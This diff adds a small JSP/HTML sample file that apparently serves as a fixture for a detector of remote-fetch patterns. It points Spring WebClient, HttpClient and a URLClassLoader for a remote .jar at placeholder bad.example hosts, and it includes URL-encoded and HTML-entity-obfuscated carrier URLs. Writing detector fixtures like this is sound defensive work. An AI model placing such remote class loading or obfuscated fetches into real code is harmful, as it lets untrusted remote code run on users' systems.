@@ -1,0 +1,15 @@
+<!DOCTYPE html>
+<html><head><title>Java WebClient / URLClassLoader IR sample</title></head>
+<body>
+<%
+// sanitized Spring WebClient / classloader remote peels (#73)
+WebClient.create("https://java-webclient.bad.example/w");
+HttpClient.create().baseUrl("https://java-baseurl.bad.example/b");
+new URLClassLoader(new URL[]{ new URL("https://java-classloader.bad.example/c.jar") });
+URLDecoder.decode("https%3A%2F%2Fjava-urldec.bad.example%2Fd", "UTF-8");
+%>
+<script>
+// static entity-encoded redirect carrier
+document.write("&#104;&#116;&#116;&#112;&#115;&#58;&#47;&#47;&#106;&#97;&#118;&#97;&#45;&#101;&#110;&#116;&#105;&#116;&#121;&#46;&#98;&#97;&#100;&#46;&#101;&#120;&#97;&#109;&#112;&#108;&#101;&#47;&#101;");
+</script>
+</body></html>
